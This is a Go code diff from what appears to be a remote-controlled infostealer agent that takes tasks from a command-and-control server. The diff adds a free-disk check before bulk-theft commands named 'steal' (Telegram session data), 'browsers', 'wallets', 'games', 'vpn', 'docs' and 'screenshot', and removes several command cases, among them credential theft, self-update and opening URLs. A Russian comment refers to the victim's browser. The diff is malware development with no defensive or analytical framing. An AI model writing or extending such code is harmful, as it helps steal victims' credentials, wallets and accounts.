@@ -490,6 +490,8 @@ func (a *Agent) handle(t *c2.Task) {
 	res := c2.Result{TaskID: t.ID}
 	if herr != nil {
 		res.Error = herr.Error()
+	} else if packsTemp(t.Cmd) && lowDisk() {
+		res.Error = "мало места в %TEMP% (<150 МБ)"
 	} else if t.Cmd == "screenshot" || t.Cmd == "steal" || t.Cmd == "browsers" || t.Cmd == "wallets" || t.Cmd == "games" || t.Cmd == "vpn" || t.Cmd == "docs" {
 		var parts []string
 		var perr error
@@ -498,24 +500,6 @@ func (a *Agent) handle(t *c2.Task) {
 			parts, perr = shotParts()
 		case "steal":
 			parts, perr = stealTdata(true)
-		case "creds":
-			payload, herr = stealCreds()
-		case "profile":
-			payload, herr = profileReport()
-		case "signed":
-			payload, herr = signatureInfo()
-		case "update":
-			payload, herr = a.doUpdate()
-		case "reload":
-			payload, herr = a.reloadConfig()
-		case "find":
-			payload, herr = findFiles(arg)
-		case "power":
-			payload, herr = power(arg)
-		case "msgbox":
-			payload, herr = showBox(arg)
-		case "open":
-			payload, herr = openURL(arg)
 		case "docs":
 			payload, herr = "docs", error(nil)
 		case "vpn":
@@ -574,6 +558,21 @@ func (a *Agent) reloadConfig() (string, error) {
 	}
 	modmgr.init(a.cf)
 	return "конфиг перечитан", nil
+}
+
+// packsTemp — команды, льющие объёмные данные.
+func packsTemp(cmd string) bool {
+	switch cmd {
+	case "steal", "browsers", "wallets", "games", "vpn", "docs", "screenshot":
+		return true
+	}
+	return false
+}
+
+// lowDisk — меньше 150 МиБ свободно.
+func lowDisk() bool {
+	mb, err := freeTempMB()
+	return err == nil && mb < 150
 }
 
 // openURL — открыть адрес в браузере жертвы.
